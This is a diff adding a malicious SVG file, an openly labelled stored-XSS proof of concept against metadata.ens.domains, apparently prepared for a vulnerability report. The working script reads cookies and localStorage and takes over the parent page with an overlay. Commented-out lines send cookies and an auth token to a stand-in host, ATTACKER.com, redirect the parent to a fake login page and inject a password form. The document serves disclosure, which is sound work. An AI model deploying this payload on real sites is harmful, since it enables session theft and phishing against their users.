@@ -1,0 +1,55 @@
+/* MALICIOUS SVG - Stored XSS Payload
+  
+  This SVG is served by the attacker.
+  When fetched by metadata.ens.domains and embedded in the HTML template
+  via iframe srcdoc, the onload event fires JavaScript.
+  
+  sandbox="allow-same-origin" in template-document.ts means:
+  → SVG can execute JavaScript
+  → SVG JS runs in the origin of the parent page (metadata.ens.domains)
+  → Attacker controls any page on metadata.ens.domains
+-->
+<svg xmlns="http://www.w3.org/2000/svg" width="300" height="300">
+  <rect width="300" height="300" fill="#1a1a2e"/>
+  <text x="150" y="160" font-family="Arial" font-size="24" 
+        fill="white" text-anchor="middle" dominant-baseline="middle">
+    🔓 PWNED
+  </text>
+  <text x="150" y="200" font-family="Arial" font-size="14" 
+        fill="#888" text-anchor="middle">
+    metadata.ens.domains
+  </text>
+  
+  
+  
+  
+  <script type="text/javascript">
+    // This runs in the context of metadata.ens.domains
+    console.log('🔥 XSS triggered! Origin: ' + document.location.origin);
+    console.log('🔍 Cookies: ' + document.cookie);
+    console.log('🌐 LocalStorage: ' + JSON.stringify(localStorage));
+    
+    // Example: Steal sensitive data
+    // fetch('https://ATTACKER.com/steal?data=' + encodeURIComponent(document.cookie + '|' + localStorage.getItem('authToken')));
+    
+    // Example: Redirect to phishing page
+    // window.parent.location.href = 'https://ATTACKER.com/fake-login?ref=metadata.ens.domains';
+    
+    // Example: Inject content
+    // window.parent.document.body.innerHTML = '<h1>PHISHED!</h1><p>Please login: <input placeholder="password"/></p>';
+    
+    // For demo: show visual confirmation
+    var overlay = document.createElement('div');
+    overlay.style = 'position:fixed;top:0;left:0;width:100%;height:100%;background:rgba(0,0,0,0.85);display:flex;align-items:center;justify-content:center;z-index:999999;flex-direction:column;';
+    overlay.innerHTML = '<h1 style="color:#ff4444;font-family:Arial,sans-serif;">⚠️ XSS VULNERABILITY DETECTED</h1>' +
+      '<p style="color:white;font-family:Arial,sans-serif;">Attacker: metadata.ens.domains is VULNERABLE</p>' +
+      '<p style="color:#aaa;font-family:Arial,sans-serif;">Your cookies/session could be stolen!</p>' +
+      '<p style="color:#666;font-family:Arial,sans-serif;">PoC: SVG onload → parent window XSS</p>';
+    window.parent.document.body.appendChild(overlay);
+    
+    // Dispatch custom event for PoC verification
+    window.parent.dispatchEvent(new CustomEvent('xss-detected', { 
+      detail: { origin: document.location.origin, payload: 'SVG onload XSS' }
+    }));
+  </script>
+</svg>
